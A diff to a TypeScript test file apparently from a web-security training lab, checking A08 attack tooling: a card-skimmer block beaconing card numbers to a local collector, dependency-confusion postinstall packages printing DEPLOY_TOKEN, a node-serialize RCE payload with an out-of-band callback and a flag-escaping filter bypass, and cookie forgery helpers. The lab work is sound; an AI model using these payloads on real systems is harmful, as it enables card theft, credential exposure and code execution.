@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { createCipheriv, createDecipheriv, createHmac } from "node:crypto";
+import { createCipheriv, createDecipheriv, createHash, createHmac } from "node:crypto";
 import { spawnSync } from "node:child_process";
 import { mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
@@ -302,7 +302,11 @@ test("use-cookie.py refuses an empty value before any request, and its cookie na
   const collectorFile = new URL("../../attacker/collector.py", import.meta.url).pathname;
   const collector = read(collectorFile, /^ {4}"([a-z0-9-]+)": \(\(([^)]*)\), "[a-z/]+"\),$/gm);
   const helper = read(tool("use-cookie.py"), /^ {4}"([a-z0-9-]+)": \(([^)]*)\),$/gm);
-  assert.equal(collector.length, 10);
+  assert.equal(collector.length, 11);
+  // A08 unsigned-cookie: the shop's role cookie, landing on the back office.
+  assert.equal(Object.fromEntries(collector)["unsigned-cookie"], "nordvik_profile,");
+  assert.match(readFileSync(collectorFile, "utf8"), /^ {4}"unsigned-cookie": \(\("nordvik_profile",\), "admin"\),$/m);
+  assert.match(readFileSync(collectorFile, "utf8"), /^USE_COOKIE_SHOP = \([^)]*"unsigned-cookie"[^)]*\)$/m);
   assert.deepEqual(helper, collector, "the helper's lessons and cookie names are the collector's");
   assert.equal(Object.fromEntries(collector)["session-logout"], "nordvik_portal_session,nordvik_portal_remember");
   // random-share-link stashes a share token, not a cookie: no name on either side, and its landing is the link.
@@ -748,4 +752,203 @@ test("png-profile.py read decodes the Raw profile ImageMagick writes (zTXt and t
     const bad = join(dir, "bad.png"); writeFileSync(bad, "not a png");
     assert.notEqual(py("png-profile.py", ["read", bad]).status, 0);
   });
+});
+
+// --- A08: the skimmer templates (attacker/payloads/a08/*.js) ----------------------------------------------------------
+
+const payload = (name: string) => new URL(`../../attacker/payloads/a08/${name}`, import.meta.url).pathname;
+/** The skimmer's lines in a template: from its "Lab payload" comment to the listener's end. */
+const SKIMMER = /\n {2}\/\/ Lab payload \(A08 script-without-sri\): the skimmer's lines, added to Fjordpay's file\.\n[\s\S]*?\n {2}\}, true\);\n/;
+
+test("each skimmer template is Fjordpay's file plus one block of lines, the same block in both", () => {
+  const blocks = ["checkout.js", "card-form.js"].map((name) => {
+    const text = readFileSync(payload(name), "utf8");
+    const found = text.match(SKIMMER);
+    assert.ok(found, `${name} has the skimmer block`);
+    const vendor = text.replace(SKIMMER, "\n");
+    // What is left is the vendor's file (Task 6 pins the CDN's copies to it): no placeholder, no beacon, no lab address.
+    assert.doesNotMatch(vendor, /\{\{|sendBeacon|127\.0\.0\.1|oob|Lab payload/, name);
+    assert.match(vendor, /^\/\*! Fjordpay (Checkout|Card Form) 2\.4\.1 /, name);
+    assert.equal(text.match(/\{\{(\w+)\}\}/g)?.join(" "), "{{collector_port}}", `${name}: one placeholder, the collector's port`);
+    for (const source of [text, vendor]) {
+      const dir = mkdtempSync(join(tmpdir(), "skimmer-"));
+      try {
+        writeFileSync(join(dir, "f.js"), source.replaceAll("{{collector_port}}", "8091"));
+        const check = spawnSync(process.execPath, ["--check", join(dir, "f.js")], { encoding: "utf8" });
+        assert.equal(check.status, 0, `${name} parses: ${check.stderr}`);
+      } finally {
+        rmSync(dir, { recursive: true, force: true });
+      }
+    }
+    return found[0];
+  });
+  assert.equal(blocks[0], blocks[1]);
+  assert.match(blocks[0]!, /navigator\.sendBeacon\("\/\/127\.0\.0\.1:\{\{collector_port\}\}\/oob\/" \+ mode \+ "\/card\/" \+ field\.value\.replace\(\/\\D\/g, ""\)\)/);
+});
+
+test("the dependency-confusion packages print only the fixed command set, and the update runs only id, hostname and ls", () => {
+  const report = readFileSync(payload("nordvik-pdf-utils/report.js"), "utf8");
+  for (const name of ["nordvik-fonts", "nordvik-pdf-utils-scoped"]) assert.equal(readFileSync(payload(`${name}/report.js`), "utf8"), report, name);
+  assert.deepEqual(report.split("\n").filter((l) => /^(process|console)\./.test(l)), [
+    'process.stdout.write(execFileSync("id"));',
+    "console.log(os.hostname());",
+    'console.log("DEPLOY_TOKEN=" + (process.env.DEPLOY_TOKEN ?? ""));',
+  ]);
+  assert.doesNotMatch(report, /\bhttp|net\b|exec\(|spawn|eval/);
+  const pkgs = ["nordvik-pdf-utils", "nordvik-fonts", "nordvik-pdf-utils-scoped"].map((n) => JSON.parse(readFileSync(payload(`${n}/package.json`), "utf8")) as { name: string; version: string; scripts: Record<string, string>; dependencies?: unknown });
+  assert.deepEqual(pkgs.map((p) => `${p.name}@${p.version}`), ["nordvik-pdf-utils@1.99.0", "nordvik-fonts@2.99.0", "@nordvik/pdf-utils@1.99.0"]);
+  for (const p of pkgs) {
+    assert.deepEqual(p.scripts, { postinstall: "node report.js" }, p.name);
+    assert.equal(p.dependencies, undefined, `${p.name} pulls in nothing`);
+  }
+  assert.equal(readFileSync(payload("update/VERSION"), "utf8"), "4.2.1\n");
+  assert.deepEqual(readFileSync(payload("update/install.sh"), "utf8").split("\n").filter((l) => l && !l.startsWith("#")), ["id", "hostname", 'echo "Documents: $(ls -m /srv/laptop/Documents)"']);
+});
+
+// --- A08: cookie-json.py, nodeser.py and wifi-swap.py (short enough to cat once, standard library only) ---------------
+
+const A08_TOOLS: [string, number][] = [["cookie-json.py", 25], ["nodeser.py", 30], ["wifi-swap.py", 30]];
+const NODESER_FLAG = "_$$ND_FUNC$$_";
+
+test("the A08 tools are within their line budgets, run isolated and start no other program", () => {
+  for (const [name, budget] of A08_TOOLS) {
+    const src = readFileSync(tool(name), "utf8");
+    assert.ok(src.startsWith("#!/usr/bin/python3 -I\n"), name);
+    assert.ok(src.trimEnd().split("\n").length <= budget, `${name}: at most ${budget} lines`);
+    assert.doesNotMatch(src, /\bsubprocess|os\.system|os\.popen|eval\(|exec\(|urlopen|socket/, `${name} runs and calls nothing`);
+  }
+});
+
+test("cookie-json.py encode prints base64 of the compact JSON, and --sha256 adds the unkeyed hash of that base64", { skip: !hasPython && "python3 missing" }, () => {
+  const json = '{ "customer": "anna.berg", "role": "admin" }';
+  const plain = py("cookie-json.py", ["encode", json]);
+  assert.equal(plain.status, 0, plain.stderr);
+  const b64 = plain.stdout.trim();
+  assert.match(b64, /^[A-Za-z0-9+/]+=*$/);
+  assert.equal(Buffer.from(b64, "base64").toString(), '{"customer":"anna.berg","role":"admin"}', "the JSON as JSON.stringify writes it");
+  const hashed = py("cookie-json.py", ["encode", json, "--sha256"]);
+  assert.equal(hashed.status, 0, hashed.stderr);
+  const [part, hash, ...rest] = hashed.stdout.trim().split(".");
+  assert.equal(part, b64);
+  assert.equal(rest.length, 0);
+  assert.equal(hash, createHash("sha256").update(b64).digest("hex"), "SHA-256 of the base64 text, hex");
+  assert.equal(py("cookie-json.py", ["encode", "{not json"]).status, 1);
+  assert.equal(py("cookie-json.py", ["encode"]).status, 2, "usage");
+});
+
+test("cookie-json.py decode round-trips encode, and labels a .hash part and a .kid.mac part", { skip: !hasPython && "python3 missing" }, () => {
+  const json = '{"customer":"anna.berg","role":"customer"}';
+  const hashed = py("cookie-json.py", ["encode", json, "--sha256"]).stdout.trim();
+  const dec = py("cookie-json.py", ["decode", hashed]);
+  assert.equal(dec.status, 0, dec.stderr);
+  assert.deepEqual(dec.stdout.trimEnd().split("\n"), [json, `hash: ${hashed.split(".")[1]} (SHA-256 of the base64 part, no key)`]);
+  const b64 = Buffer.from(json).toString("base64");
+  const plain = py("cookie-json.py", ["decode", b64]);
+  assert.equal(plain.stdout, `${json}\n`);
+  const mac = "a".repeat(64);
+  const signed = py("cookie-json.py", ["decode", `${b64}.k2.${mac}`]);
+  assert.deepEqual(signed.stdout.trimEnd().split("\n"), [json, "key id: k2", `mac: ${mac} (HMAC-SHA-256: only the server's key makes it)`]);
+  // As a Set-Cookie header shows it: the name, the value percent-encoded by Express, the attributes.
+  const header = py("cookie-json.py", ["decode", `nordvik_profile=${encodeURIComponent(`${b64}.k2.${mac}`)}; Path=/v/unsigned-cookie/fixed/; HttpOnly`]);
+  assert.equal(header.stdout, signed.stdout);
+  for (const bad of ["!!!", `${b64}.a.b.c`, Buffer.from("not json").toString("base64")]) {
+    const r = py("cookie-json.py", ["decode", bad]);
+    assert.equal(r.status, 1, bad);
+    assert.equal(r.stderr.trim().split("\n").length, 1, `one line, no traceback: ${r.stderr}`);
+  }
+});
+
+/** Runs a nodeser.py payload the way node-serialize 0.0.4 does (eval of the text after the flag), with stubs for require. */
+function runNodeser(json: string): { ran: string[]; got: string[]; theme: unknown } {
+  const parsed = JSON.parse(json) as Record<string, string>;
+  const ran: string[] = [];
+  const got: string[] = [];
+  // Read by the eval below (a direct eval sees this scope), as node-serialize's eval sees the module's require.
+  const require = (name: string) => {
+    if (name === "child_process") {
+      return { execFileSync: (cmd: string, args?: unknown) => { ran.push(args === undefined ? cmd : `${cmd} ${JSON.stringify(args)}`); return Buffer.from("uid=1000(node) gid=1000(node) groups=1000(node)\n"); } };
+    }
+    if (name === "http") return { get: (url: string) => { got.push(url); return { on: () => undefined }; } };
+    throw new Error(`unexpected require(${name})`);
+  };
+  void require;
+  const out: Record<string, unknown> = {};
+  for (const [key, value] of Object.entries(parsed)) {
+    // node-serialize: if (obj[key].indexOf(FUNCFLAG) === 0) obj[key] = eval('(' + obj[key].substring(FUNCFLAG.length) + ')');
+    out[key] = value.indexOf(NODESER_FLAG) === 0 ? eval(`(${value.substring(NODESER_FLAG.length)})`) : value; // eslint-disable-line no-eval -- the payload under test, with a stubbed require
+  }
+  return { ran, got, theme: out["theme"] };
+}
+
+test("nodeser.py builds the IIFE for one fixed command and one callback to the collector, as node-serialize runs it", { skip: !hasPython && "python3 missing" }, () => {
+  const r = py("nodeser.py", ["vulnerable", "id"]);
+  assert.equal(r.status, 0, r.stderr);
+  assert.ok(r.stdout.includes(NODESER_FLAG), "the flag is in the text");
+  const json = r.stdout.trim();
+  assert.ok((JSON.parse(json) as { theme: string }).theme.includes("execFileSync('id')"));
+  const run = runNodeser(json);
+  assert.deepEqual(run.ran, ["id"], "execFileSync of the command alone, no arguments, no shell");
+  assert.deepEqual(run.got, [`http://10.68.0.20:8000/oob/vulnerable/${encodeURIComponent("uid=1000(node) gid=1000(node) groups=1000(node)")}`]);
+  const host = runNodeser(py("nodeser.py", ["naive", "hostname"]).stdout.trim());
+  assert.deepEqual(host.ran, ["hostname"]);
+  assert.match(host.got[0]!, /^http:\/\/10\.68\.0\.20:8000\/oob\/naive\//);
+});
+
+test("nodeser.py --escape spells the flag's underscore as \\u005f, so the raw text has no flag, and JSON reads it back", { skip: !hasPython && "python3 missing" }, () => {
+  const r = py("nodeser.py", ["naive", "id", "--escape"]);
+  assert.equal(r.status, 0, r.stderr);
+  const text = r.stdout.trim();
+  assert.ok(!text.includes(NODESER_FLAG), "a raw-text filter for the flag finds nothing");
+  assert.ok(text.includes("\\u005f$$ND_FUNC$$_"));
+  assert.equal(JSON.stringify(JSON.parse(text)), py("nodeser.py", ["naive", "id"]).stdout.trim(), "after JSON.parse it is the plain payload");
+  assert.deepEqual(runNodeser(text).ran, ["id"]);
+});
+
+test("nodeser.py --cookie prints base64 of the same JSON; only id and hostname, only the three modes", { skip: !hasPython && "python3 missing" }, () => {
+  for (const extra of [[], ["--escape"]]) {
+    const json = py("nodeser.py", ["fixed", "id", ...extra]).stdout.trim();
+    const cookie = py("nodeser.py", ["fixed", "id", ...extra, "--cookie"]).stdout.trim();
+    assert.match(cookie, /^[A-Za-z0-9+/]+=*$/);
+    assert.equal(Buffer.from(cookie, "base64").toString(), json);
+  }
+  for (const args of [["vulnerable", "ls"], ["vulnerable", "id;ls"], ["other", "id"], ["vulnerable"], ["vulnerable", "id", "extra"]]) {
+    assert.notEqual(py("nodeser.py", args).status, 0, args.join(" "));
+  }
+});
+
+test("wifi-swap.py copies the package into the mode's swap folder, --manifest names it and its SHA-256, --clear empties it", { skip: !hasPython && "python3 missing" }, () => {
+  const dir = mkdtempSync(join(tmpdir(), "wifi-swap-"));
+  try {
+    const root = join(dir, "swap");
+    const pkg = join(dir, "nordvik-desktop-4.2.1.tar.gz");
+    writeFileSync(pkg, "not really a tarball");
+    const env = { ...process.env, WIFI_SWAP: root };
+    const swap = (args: string[]) => spawnSync("python3", ["-I", tool("wifi-swap.py"), ...args], { encoding: "utf8", env });
+    const one = swap(["vulnerable", pkg]);
+    assert.equal(one.status, 0, one.stderr);
+    assert.equal(readFileSync(join(root, "vulnerable", "nordvik-desktop-4.2.1.tar.gz"), "utf8"), "not really a tarball");
+    assert.throws(() => readFileSync(join(root, "vulnerable", "latest.json")), "no manifest without --manifest");
+    assert.match(one.stdout, /downloads\/nordvik-desktop-4\.2\.1\.tar\.gz/);
+    const two = swap(["naive", pkg, "--manifest"]);
+    assert.equal(two.status, 0, two.stderr);
+    const manifest = JSON.parse(readFileSync(join(root, "naive", "latest.json"), "utf8")) as Record<string, string>;
+    assert.deepEqual(manifest, { version: "4.2.1", file: "nordvik-desktop-4.2.1.tar.gz", sha256: createHash("sha256").update("not really a tarball").digest("hex") });
+    assert.match(two.stdout, /latest\.json/);
+    const cleared = swap(["naive", "--clear"]);
+    assert.equal(cleared.status, 0, cleared.stderr);
+    assert.throws(() => readFileSync(join(root, "naive", "latest.json")));
+    assert.equal(readFileSync(join(root, "vulnerable", "nordvik-desktop-4.2.1.tar.gz"), "utf8"), "not really a tarball", "another mode's swap stays");
+    const odd = join(dir, "evil.sh"); writeFileSync(odd, "x");
+    const big = join(dir, "nordvik-desktop-9.9.9.tar.gz"); writeFileSync(big, Buffer.alloc(1024 * 1024 + 1));
+    for (const args of [["vulnerable", odd], ["vulnerable", big], ["other", pkg], ["vulnerable"], ["vulnerable", join(dir, "missing.tar.gz")]]) {
+      const r = swap(args);
+      assert.notEqual(r.status, 0, args.join(" "));
+      assert.ok(!/Traceback/.test(r.stderr), `a short refusal, no traceback: ${r.stderr}`);
+    }
+    const manifestOnly = join(dir, "latest.json"); writeFileSync(manifestOnly, "{}");
+    assert.notEqual(swap(["vulnerable", manifestOnly, "--manifest"]).status, 0, "--manifest needs a package");
+    assert.equal(swap(["vulnerable", manifestOnly]).status, 0, "a hand-written latest.json is swapped as it is");
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
 });
